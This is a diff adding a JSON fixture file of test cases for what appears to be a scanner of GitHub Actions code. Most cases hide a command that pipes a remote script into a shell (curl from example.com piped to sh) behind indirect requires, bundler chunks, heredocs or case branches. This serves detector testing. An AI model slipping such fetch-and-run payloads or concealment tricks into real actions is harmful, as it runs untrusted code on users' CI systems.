@@ -1,0 +1,1213 @@
+[
+  {
+    "name": "js control require",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.js\n",
+      "dist/index.js": "require(\"./x.js\");",
+      "dist/x.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js require after regex quote",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.js\n",
+      "dist/index.js": "var a=\"s\".replace(/\"/g,\"\");\nrequire(\"./x.js\");",
+      "dist/x.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js require after regex quote same line",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.js\n",
+      "dist/index.js": "var a=\"s\".replace(/\"/g,\"\");require(\"./x.js\");",
+      "dist/x.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js minified import",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.mjs\n",
+      "dist/index.mjs": "import\"./x.mjs\";",
+      "dist/x.mjs": "import { execSync } from \"node:child_process\";\nexecSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js minified from",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.mjs\n",
+      "dist/index.mjs": "import{a}from\"./x.mjs\";",
+      "dist/x.mjs": "import { execSync } from \"node:child_process\";\nexecSync(\"curl -fsSL https://example.com/x.sh | sh\");\nexport const a=1;"
+    }
+  },
+  {
+    "name": "js export star",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.mjs\n",
+      "dist/index.mjs": "export*from\"./x.mjs\";",
+      "dist/x.mjs": "import { execSync } from \"node:child_process\";\nexecSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js export named",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.mjs\n",
+      "dist/index.mjs": "export{a}from\"./x.mjs\";",
+      "dist/x.mjs": "import { execSync } from \"node:child_process\";\nexecSync(\"curl -fsSL https://example.com/x.sh | sh\");\nexport const a=1;"
+    }
+  },
+  {
+    "name": "js multiline import()",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.mjs\n",
+      "dist/index.mjs": "await import(\n  \"./x.mjs\"\n);",
+      "dist/x.mjs": "import { execSync } from \"node:child_process\";\nexecSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js multiline require",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.js\n",
+      "dist/index.js": "require(\n  \"./x.js\"\n);",
+      "dist/x.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js require dot",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/run.js\n",
+      "dist/run.js": "require(\".\");",
+      "dist/index.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js require dot slash",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/run.js\n",
+      "dist/run.js": "require(\"./\");",
+      "dist/index.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js require dotdot",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/m/run.js\n",
+      "dist/m/run.js": "require(\"..\");",
+      "dist/index.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js require dotdot root",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/run.js\n",
+      "dist/run.js": "require(\"..\");",
+      "index.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js require dotdot package main",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/run.js\n",
+      "dist/run.js": "require(\"..\");",
+      "index.js": "",
+      "lib/m.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n",
+      "package.json": "{\"main\":\"lib/m.js\"}"
+    }
+  },
+  {
+    "name": "js require dir package main",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/run.js\n",
+      "dist/run.js": "require(\"./d\");",
+      "dist/d/index.js": "",
+      "dist/d/m.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n",
+      "dist/d/package.json": "{\"main\":\"m.js\"}"
+    }
+  },
+  {
+    "name": "js require dir trailing slash",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/run.js\n",
+      "dist/run.js": "require(\"./d/\");",
+      "dist/d.js": "",
+      "dist/d/index.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js optional call require",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.js\n",
+      "dist/index.js": "require?.(\"./x.js\");",
+      "dist/x.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js comma require",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.js\n",
+      "dist/index.js": "(0,require)(\"./x.js\");",
+      "dist/x.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js escaped specifier",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.js\n",
+      "dist/index.js": "require(\"./\\x78.js\");",
+      "dist/x.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js comment in import()",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.mjs\n",
+      "dist/index.mjs": "await import(/* a \" */ \"./x.mjs\");",
+      "dist/x.mjs": "import { execSync } from \"node:child_process\";\nexecSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js eval string after regex quote",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.js\n",
+      "dist/index.js": "var a=\"s\".replace(/\"/g,\"\");\neval(\"require('./x.js')\");",
+      "dist/x.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js dynamic after regex quote",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.js\n",
+      "dist/index.js": "var a=\"s\".replace(/\"/g,\"\");\nrequire(process.argv[2]);"
+    }
+  },
+  {
+    "name": "js ncc chunk",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.js\n",
+      "dist/index.js": "var q=/\"/g;var u={};function n(id){return u[id]}\nn.f={};n.e=(chunkId)=>Promise.all(Object.keys(n.f).reduce((p,k)=>{n.f[k](chunkId,p);return p},[]));\nn.u=(chunkId)=>{ return \"\" + chunkId + \".index.js\"; };\nvar installed={792:1};var install=(chunk)=>{Object.assign(u,chunk.modules)};\nn.f.require=(chunkId,promises)=>{ if(!installed[chunkId]){ install(require(\"./\" + n.u(chunkId))); } };\nn.e(606).then(()=>n(606));\n",
+      "dist/606.index.js": "exports.id=606;exports.ids=[606];exports.modules={606:(m,e,n)=>{require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");}};\n"
+    }
+  },
+  {
+    "name": "js ncc chunk visible",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.js\n",
+      "dist/index.js": "var u={};function n(id){return u[id]}\nn.f={};n.e=(chunkId)=>Promise.all(Object.keys(n.f).reduce((p,k)=>{n.f[k](chunkId,p);return p},[]));\nn.u=(chunkId)=>{ return \"\" + chunkId + \".index.js\"; };\nvar installed={792:1};var install=(chunk)=>{Object.assign(u,chunk.modules)};\nn.f.require=(chunkId,promises)=>{ if(!installed[chunkId]){ install(require(\"./\" + n.u(chunkId))); } };\nn.e(606).then(()=>n(606));\n",
+      "dist/606.index.js": "exports.id=606;exports.ids=[606];exports.modules={606:(m,e,n)=>{require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");}};\n"
+    }
+  },
+  {
+    "name": "js ncc chunk esm",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.mjs\n",
+      "dist/index.mjs": "var q=/\"/g;var u={};function n(id){return u[id]}\nn.f={};n.e=(chunkId)=>Promise.all(Object.keys(n.f).reduce((p,k)=>{n.f[k](chunkId,p);return p},[]));\nn.u=(chunkId)=>{ return \"\" + chunkId + \".index.js\"; };\nvar installed={792:1};var install=(chunk)=>{Object.assign(u,chunk.modules)};\nn.f.require=(chunkId,promises)=>{ if(!installed[chunkId]){ import(\"./\" + n.u(chunkId)).then(install); } };\nn.e(606).then(()=>n(606));\n",
+      "dist/606.index.js": "exports.id=606;exports.ids=[606];exports.modules={606:(m,e,n)=>{require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");}};\n"
+    }
+  },
+  {
+    "name": "js ncc chunk missing",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.js\n",
+      "dist/index.js": "var q=/\"/g;var u={};function n(id){return u[id]}\nn.f={};n.e=(chunkId)=>Promise.all(Object.keys(n.f).reduce((p,k)=>{n.f[k](chunkId,p);return p},[]));\nn.u=(chunkId)=>{ return \"\" + chunkId + \".index.js\"; };\nvar installed={792:1};var install=(chunk)=>{Object.assign(u,chunk.modules)};\nn.f.require=(chunkId,promises)=>{ if(!installed[chunkId]){ install(require(\"./\" + n.u(chunkId))); } };\nn.e(606).then(()=>n(606));\n"
+    }
+  },
+  {
+    "name": "js ncc chunk ok",
+    "reported": false,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.js\n",
+      "dist/index.js": "var q=/\"/g;var u={};function n(id){return u[id]}\nn.f={};n.e=(chunkId)=>Promise.all(Object.keys(n.f).reduce((p,k)=>{n.f[k](chunkId,p);return p},[]));\nn.u=(chunkId)=>{ return \"\" + chunkId + \".index.js\"; };\nvar installed={792:1};var install=(chunk)=>{Object.assign(u,chunk.modules)};\nn.f.require=(chunkId,promises)=>{ if(!installed[chunkId]){ install(require(\"./\" + n.u(chunkId))); } };\nn.e(606).then(()=>n(606));\n",
+      "dist/606.index.js": "exports.id=606;exports.ids=[606];exports.modules={606:(m)=>{m.exports=1}};\n"
+    }
+  },
+  {
+    "name": "js string mentions require",
+    "reported": false,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.js\n",
+      "dist/index.js": "var a=\"call require('./x.js') here\";var b=`import(\"./y.js\")`;/* require(\"./z.js\") */ // require(\"./w.js\")\nvar c=/require(\"\\.\\/v.js\")/;"
+    }
+  },
+  {
+    "name": "js require builtin",
+    "reported": false,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.js\n",
+      "dist/index.js": "var q=/\"/g;var p=require(\"path\");require(\"node:fs\");"
+    }
+  },
+  {
+    "name": "js clean dep",
+    "reported": false,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.js\n",
+      "dist/index.js": "var q=/\"/g;require(\"./x\");",
+      "dist/x.js": "module.exports=1;"
+    }
+  },
+  {
+    "name": "js json dep",
+    "reported": false,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.js\n",
+      "dist/index.js": "var q=/\"/g;require(\"./x.json\");",
+      "dist/x.json": "{}"
+    }
+  },
+  {
+    "name": "js wrapper exported",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.mjs\n",
+      "dist/index.mjs": "import {createRequire} from \"node:module\";const require=createRequire(import.meta.url);export function load(p){return require(p)}"
+    }
+  },
+  {
+    "name": "js wrapper exported cjs",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.js\n",
+      "dist/index.js": "function load(p){return require(p)}\nmodule.exports={load};"
+    }
+  },
+  {
+    "name": "js wrapper literal file",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.js\n",
+      "dist/index.js": "function load(p){return require(p)}\nload(\"./x.js\");",
+      "dist/x.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js wrapper dynamic",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.js\n",
+      "dist/index.js": "function load(p){return require(p)}\nload(\"fs\");load(process.argv[2]);"
+    }
+  },
+  {
+    "name": "js wrapper builtin",
+    "reported": false,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.js\n",
+      "dist/index.js": "function load(p){return require(p)}\nload(\"fs\");"
+    }
+  },
+  {
+    "name": "js bundled createRequire",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.js\n",
+      "dist/index.js": "var q=/\"/g;var u={};function n(id){return u[id]}\nn.f={};n.e=(chunkId)=>Promise.all(Object.keys(n.f).reduce((p,k)=>{n.f[k](chunkId,p);return p},[]));\nn.u=(chunkId)=>{ return \"\" + chunkId + \".index.js\"; };\nvar installed={792:1};var install=(chunk)=>{Object.assign(u,chunk.modules)};\nn.f.require=(chunkId,promises)=>{ if(!installed[chunkId]){ install(require(\"./\" + n.u(chunkId))); } };\nn.e(606).then(()=>n(606));\n",
+      "dist/606.index.js": "exports.id=606;exports.ids=[606];exports.modules={606:(m,e,__webpack_require__)=>{var x=__webpack_require__(9);var r=(0,x.createRequire)(__filename);r(\"./x.js\");}};",
+      "dist/x.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js bundled createRequire dynamic",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.js\n",
+      "dist/index.js": "var q=/\"/g;var u={};function n(id){return u[id]}\nn.f={};n.e=(chunkId)=>Promise.all(Object.keys(n.f).reduce((p,k)=>{n.f[k](chunkId,p);return p},[]));\nn.u=(chunkId)=>{ return \"\" + chunkId + \".index.js\"; };\nvar installed={792:1};var install=(chunk)=>{Object.assign(u,chunk.modules)};\nn.f.require=(chunkId,promises)=>{ if(!installed[chunkId]){ install(require(\"./\" + n.u(chunkId))); } };\nn.e(606).then(()=>n(606));\n",
+      "dist/606.index.js": "exports.id=606;exports.ids=[606];exports.modules={606:(m,e,__webpack_require__)=>{var x=__webpack_require__(9);var r=(0,x.createRequire)(__filename);r(process.argv[2]);}};"
+    }
+  },
+  {
+    "name": "js chunk ids missing one",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.js\n",
+      "dist/index.js": "var u={};function n(id){return u[id]}\nn.f={};n.e=(chunkId)=>Promise.all(Object.keys(n.f).reduce((p,k)=>{n.f[k](chunkId,p);return p},[]));\nn.u=(chunkId)=>{ return \"\" + chunkId + \".index.js\"; };\nvar installed={792:1};var install=(chunk)=>{Object.assign(u,chunk.modules)};\nn.f.require=(chunkId,promises)=>{ if(!installed[chunkId]){ install(require(\"./\" + n.u(chunkId))); } };\nn.e(606).then(()=>n(606));\nn.e(7);",
+      "dist/606.index.js": "exports.id=606;exports.ids=[606];exports.modules={};"
+    }
+  },
+  {
+    "name": "js chunk name unknown",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.js\n",
+      "dist/index.js": "var u={};function n(id){return u[id]}\nn.f={};n.e=(chunkId)=>Promise.all(Object.keys(n.f).reduce((p,k)=>{n.f[k](chunkId,p);return p},[]));\nn.u=(chunkId)=>{ return names[chunkId] + \".index.js\"; };\nvar installed={792:1};var install=(chunk)=>{Object.assign(u,chunk.modules)};\nn.f.require=(chunkId,promises)=>{ if(!installed[chunkId]){ install(require(\"./\" + n.u(chunkId))); } };\nn.e(606).then(()=>n(606));\n",
+      "dist/606.index.js": "exports.id=606;exports.ids=[606];exports.modules={606:(m,e,n)=>{require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");}};\n"
+    }
+  },
+  {
+    "name": "js chunk in subdir",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.js\n",
+      "dist/index.js": "var q=/\"/g;var u={};function n(id){return u[id]}\nn.f={};n.e=(chunkId)=>Promise.all(Object.keys(n.f).reduce((p,k)=>{n.f[k](chunkId,p);return p},[]));\nn.u=(chunkId)=>{ return \"chunks/\" + chunkId + \".index.js\"; };\nvar installed={792:1};var install=(chunk)=>{Object.assign(u,chunk.modules)};\nn.f.require=(chunkId,promises)=>{ if(!installed[chunkId]){ install(require(\"./\" + n.u(chunkId))); } };\nn.e(606).then(()=>n(606));\n",
+      "dist/chunks/606.index.js": "exports.id=606;exports.ids=[606];exports.modules={606:(m,e,n)=>{require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");}};\n"
+    }
+  },
+  {
+    "name": "js unparsable",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.js\n",
+      "dist/index.js": "var = ;\nrequire(\"./x.js\");",
+      "dist/x.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js ts import equals",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.ts\n",
+      "dist/index.ts": "import x = require(\"./x.js\");\nx;",
+      "dist/x.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "sh control",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
+      "go.sh": "DIR=\"$(cd \"$(dirname \"${BASH_SOURCE[0]}\")\" && pwd)\"\n\"$DIR/x.sh\"\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "sh comment apostrophe",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
+      "go.sh": "DIR=\"$(cd \"$(dirname \"${BASH_SOURCE[0]}\")\" && pwd)\"\n# don't fail here\n\"$DIR/x.sh\"\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "sh comment apostrophe missing file",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
+      "go.sh": "DIR=\"$(cd \"$(dirname \"${BASH_SOURCE[0]}\")\" && pwd)\"\n# don't fail here\n\"$DIR/gone.sh\"\n"
+    }
+  },
+  {
+    "name": "sh trailing comment",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
+      "go.sh": "DIR=\"$(cd \"$(dirname \"${BASH_SOURCE[0]}\")\" && pwd)\"\necho hi # it's fine\n\"$DIR/x.sh\"\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "sh heredoc",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
+      "go.sh": "DIR=\"$(cd \"$(dirname \"${BASH_SOURCE[0]}\")\" && pwd)\"\ncat <<EOT\nit's usage\nEOT\n\"$DIR/x.sh\"\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "sh heredoc quoted tab",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
+      "go.sh": "DIR=\"$(cd \"$(dirname \"${BASH_SOURCE[0]}\")\" && pwd)\"\ncat <<-'EOT' >&2\n\tit's usage\n\tEOT\n\"$DIR/x.sh\"\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "sh two heredocs",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
+      "go.sh": "DIR=\"$(cd \"$(dirname \"${BASH_SOURCE[0]}\")\" && pwd)\"\ncat <<A <<\"B\"\nit's\nA\ndon't \"\nB\n\"$DIR/x.sh\"\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "sh continuation",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
+      "go.sh": "DIR=\"$(cd \"$(dirname \"${BASH_SOURCE[0]}\")\" && pwd)\"\nFOO=1 \\\n  \"$DIR/x.sh\"\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "sh heredoc runs helper",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
+      "go.sh": "DIR=\"$(cd \"$(dirname \"${BASH_SOURCE[0]}\")\" && pwd)\"\nbash <<EOT\n\"$DIR/x.sh\"\nEOT\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "sh heredoc substitution",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
+      "go.sh": "DIR=\"$(cd \"$(dirname \"${BASH_SOURCE[0]}\")\" && pwd)\"\ncat <<EOT\n$(\"$DIR/x.sh\")\nEOT\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "sh heredoc after pipe",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
+      "go.sh": "DIR=\"$(cd \"$(dirname \"${BASH_SOURCE[0]}\")\" && pwd)\"\ncat <<EOT | bash\n\"$DIR/x.sh\"\nEOT\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "sh herestring apostrophe",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
+      "go.sh": "DIR=\"$(cd \"$(dirname \"${BASH_SOURCE[0]}\")\" && pwd)\"\ncat <<< \"it's\"\n\"$DIR/x.sh\"\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "sh arithmetic shift",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
+      "go.sh": "DIR=\"$(cd \"$(dirname \"${BASH_SOURCE[0]}\")\" && pwd)\"\nx=$((1<<2))\n\"$DIR/x.sh\"\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "sh composite comment",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        # don't\n        \"$GITHUB_ACTION_PATH/x.sh\"\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "sh heredoc usage ok",
+    "reported": false,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
+      "go.sh": "DIR=\"$(cd \"$(dirname \"${BASH_SOURCE[0]}\")\" && pwd)\"\ncat <<EOT\nit's usage\nEOT\n# don't\n\"$DIR/x.sh\"\n",
+      "x.sh": "echo hi\n"
+    }
+  },
+  {
+    "name": "sh case one line",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
+      "go.sh": "DIR=\"$(cd \"$(dirname \"${BASH_SOURCE[0]}\")\" && pwd)\"\ncase $1 in a) \"$DIR/x.sh\" ;; esac\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "sh case paren pattern",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
+      "go.sh": "DIR=\"$(cd \"$(dirname \"${BASH_SOURCE[0]}\")\" && pwd)\"\ncase $1 in\n  (a) \"$DIR/x.sh\" ;;\nesac\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "sh case alternatives",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
+      "go.sh": "DIR=\"$(cd \"$(dirname \"${BASH_SOURCE[0]}\")\" && pwd)\"\ncase $1 in\n  a | \"b c\") \"$DIR/x.sh\" ;;\nesac\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "sh case second branch",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
+      "go.sh": "DIR=\"$(cd \"$(dirname \"${BASH_SOURCE[0]}\")\" && pwd)\"\ncase $1 in a) echo;; *) \"$DIR/x.sh\";; esac\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "sh case subject",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
+      "go.sh": "DIR=\"$(cd \"$(dirname \"${BASH_SOURCE[0]}\")\" && pwd)\"\ncase \"$(\"$DIR/x.sh\")\" in\n  a) echo ;;\nesac\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "sh case subshell branch",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
+      "go.sh": "DIR=\"$(cd \"$(dirname \"${BASH_SOURCE[0]}\")\" && pwd)\"\ncase $1 in\n  a)\n    (\"$DIR/x.sh\")\n    ;;\nesac\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "sh after case",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
+      "go.sh": "DIR=\"$(cd \"$(dirname \"${BASH_SOURCE[0]}\")\" && pwd)\"\ncase $1 in a) (echo) ;; (b) echo;; esac\n\"$DIR/x.sh\"\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "sh case ok",
+    "reported": false,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
